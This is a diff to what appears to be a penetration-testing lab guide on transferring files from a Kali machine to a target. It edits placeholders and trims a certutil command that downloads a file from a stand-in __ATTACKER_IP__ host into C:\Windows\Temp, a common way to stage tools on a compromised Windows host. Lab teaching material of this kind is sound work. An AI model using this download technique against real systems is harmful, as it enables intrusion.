@@ -16,7 +16,7 @@ Confirm:
 - The file is appropriate for the target architecture and OS.
 - The transfer method is permitted by the lab scope.
 
-Use ip -br addr or ip route get TARGET on Kali to identify the interface/address used to reach the target.
+Use ip -br addr or ip route get `__TARGET_IP__` on Kali to identify the interface/address used to reach the target.
 
 ## 2. Serve a file from Kali
 
@@ -103,7 +103,7 @@ Certutil:
 
 ~~~cmd
 REM Use certutil to download a file or calculate its hash.
-certutil.exe -urlcache -split -f http://__ATTACKER_IP__:8000/__FILE_NAME__ C:\Windows\Temp\__FILE_NAME__
+certutil.exe -urlcache -f http://__ATTACKER_IP__:8000/__FILE_NAME__ C:\Windows\Temp\__FILE_NAME__
 ~~~
 
 **Command breakdown**
@@ -114,7 +114,7 @@ certutil.exe -urlcache -split -f http://__ATTACKER_IP__:8000/__FILE_NAME__ C:\Wi
 | `-urlcache` | Command option | Selects certutil's URL-cache operation. With a URL, it can fetch the resource into the local URL cache. |
 | `__ATTACKER_IP__` | Placeholder | Kali/VPN IP address reachable from the target. |
 | `__FILE_NAME__` | Placeholder | Name of the file. |
-| `-split` | Option | An additional certutil option supported by the URL-cache operation. Check `certutil -URLcache -?` on the target version for its exact behaviour. |
+
 | `-f` | Option | Forces certutil to fetch the specified URL and update the cache. |
 
 
